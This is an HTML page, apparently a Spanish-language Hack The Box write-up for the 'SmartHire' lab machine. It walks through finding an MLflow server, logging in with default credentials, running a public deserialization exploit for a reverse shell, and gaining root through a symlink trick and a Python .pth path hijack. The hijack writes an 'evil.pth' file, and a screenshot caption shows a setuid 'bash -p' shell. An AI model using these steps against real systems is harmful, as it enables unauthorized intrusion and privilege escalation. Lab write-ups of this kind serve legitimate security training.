@@ -1,0 +1,133 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>SmartHire - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="SmartHire, una máquina medium de Hack The Box con Active Directory, Privilege Escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">SmartHire</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-05-28">28 de mayo de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>8 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Windows</span>
+                <span class="writeup-tag">Active Directory</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/smarthire/smarthire.png"
+              alt="SmartHire"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/01.png" alt="22/tcp open ssh OpenSSH 8.9p1 Ubuntu 3ubuntu@.15 (Ubuntu Linux; protocol 2.0)" width="1105" height="472" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/02.png" alt="http://smarthire.htb 200 0K CountryRESERVEDZZ, HTML5, HTTPServerUbuntu Linuxnginx" width="1863" height="138" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/03.png" alt="d e«  C O &amp; Noseguro http://smarthire.htb" width="1919" height="783" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/04.png" alt="Quick Actions" width="1357" height="837" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/05.png" alt="/usr/1lib/python3/dist-packages/wfuzz/__init__.py:34: UserWarning:Pycurl is not compiled a" width="1767" height="387" loading="lazy" decoding="async"></figure>
+          <p>Usa Http credentials</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/06.png" alt="You are not authenticated. Please see https://www.mlflow.org/docs/latest/auth/index html#a" width="1186" height="164" loading="lazy" decoding="async"></figure>
+          <p>Parece que usa mlflow</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/07.png" alt="http://models.smarthire.htb 401 Unauthorized CountryRESERVEDZZ, HTTPServerUbuntu Li" width="1919" height="182" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/08.png" alt="file_utils.pythat allows local attackers to tamper with model artifacts and achieve" width="794" height="390" loading="lazy" decoding="async"></figure>
+          <p>Hay un autenticathion bypass</p>
+          <p>Las credenciales por defecto eran admin/password</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/09.png" alt="* Summary: A deserialization vulnerability exists in the mlflow.pyfunc.load model function" width="1127" height="187" loading="lazy" decoding="async"></figure>
+          <p>Encontramos este exploit</p>
+          <p>https://github.com/tristanqtn/CVE-2024-37054/tree/main</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/10.png" alt=" python exploit.py --mlflow http://models.smarthire.htb --user admin --pass password revs" width="1348" height="740" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/11.png" alt="svcweb@smarthire:/var/www/smarthire.htb$ whoami" width="796" height="447" loading="lazy" decoding="async"></figure>
+          <p>Una base de datos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/12.png" alt="SQLite version 3.40.1 2022-12-28 14:03:47" width="1919" height="350" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/13.png" alt="env_reset, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin, " width="1085" height="237" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/14.png" alt="svcweb@smarthire: /opt/tools/mlflow_ctl/plugins$ 1s -la" width="1063" height="267" loading="lazy" decoding="async"></figure>
+          <p>Entonces</p>
+          <p>Si observamos el código</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/15.png" alt="import mlflow_actions, backup_models" width="707" height="110" loading="lazy" decoding="async"></figure>
+          <p>Importa esas dos librerías</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/16.png" alt="svcweb@smarthire:/opt/tools/mlflow_ctl/plugins/core$ 1s -la" width="725" height="278" loading="lazy" decoding="async"></figure>
+          <p>Si revisamos el código de backup_models</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/17.png" alt="This plugin handles periodic backups of MLflow run artifacts." width="1404" height="961" loading="lazy" decoding="async"></figure>
+          <p>Comprime todo lo que se encuentra en /opt/mlflow/app/mlruns</p>
+          <p>Que es donde están los modelos</p>
+          <p>Entonces, como somos svcweb, veamos si tenemos permisos de escritura en ese directorio</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/18.png" alt="svcweb@smarthire: /opt/tools/mlflow_ctl/plugins/core$ s -la /opt/mlflow/app/mlruns" width="986" height="289" loading="lazy" decoding="async"></figure>
+          <p>Lo tenemos, entonces, podemos crear un link simbólico que apunte a /root/</p>
+          <p>Y como esto lo podemos ejecutar como root, podríamos ver si nos agrega la carpeta de root al comprimido</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/19.png" alt="svcweb@smarthire:/opt/mlflow/app/mlruns/models$ ln -s /root/ modelol" width="1003" height="267" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/20.png" alt="svcweb@smarthire:/opt/tools/mlflow_ctl/plugins/core$ sudo -u root /usr/bin/python3.10 /opt" width="1524" height="148" loading="lazy" decoding="async"></figure>
+          <p>Nos la transferimos a la máquina</p>
+          <p>Y no lo resuelve, solo lo crea como link simbólico</p>
+          <p>Pero, hay algo que nos llama la atención</p>
+          <p>Si revisamos</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/21.png" alt="BASE_DIR = Path(__Tile__).resolve().parent" width="572" height="175" loading="lazy" decoding="async"></figure>
+          <p>Itera por los directorios dentro de plugins en esa carpet, en donde se encuentra el directorio devs</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/22.png" alt="svcweb@smarthire: /opt/tools/mlflow_ctl$ s -la plugins/" width="957" height="234" loading="lazy" decoding="async"></figure>
+          <p>En el cuál tenemos permisos de escritura porque somos parte del grupo devs</p>
+          <p>Luego, se agrega cad directorio en</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/23.png" alt="stte.addsttét:ir( str(path))" width="405" height="36" loading="lazy" decoding="async"></figure>
+          <p>Pero qué hace eso?</p>
+          <p>Agrega ese directorio como fuente de módulos, pero lo importante es que carga los archivos .pth dentro del directorio que agrega y las líneas que empiezan por "import" en un pth se ejecutan como código python</p>
+          <p>Entonces, podemos hacer lo siguiente</p>
+          <pre data-language=""><code>echo 'import sys; sys.path.insert(0, "/opt/tools/mlflow_ctl/plugins/dev")' &gt; evil.pth</code></pre>
+          <p>Metemos el directorio donde sí tenemos permisos de escritura como la primera ruta de dónde se buscan los módulos de python</p>
+          <p>De esta manera podríamos hacer un syspath hijacking</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/24.png" alt="svcweb@smarthire:/opt/tools/mlflow_ctl/plugins/dev$ echo 'import os; os.system(chmod u+s " width="1381" height="107" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/25.png" alt="svcweb@smarthire:/opt/tools/mlflow_ctl/plugins/dev$ echo 'import sys; sys.path.insert(@, " width="1512" height="289" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/smarthire/26.png" alt="svcweb@smarthire:/opt/tools/mlflow_ctl/plugins/dev$ bash -p" width="685" height="153" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
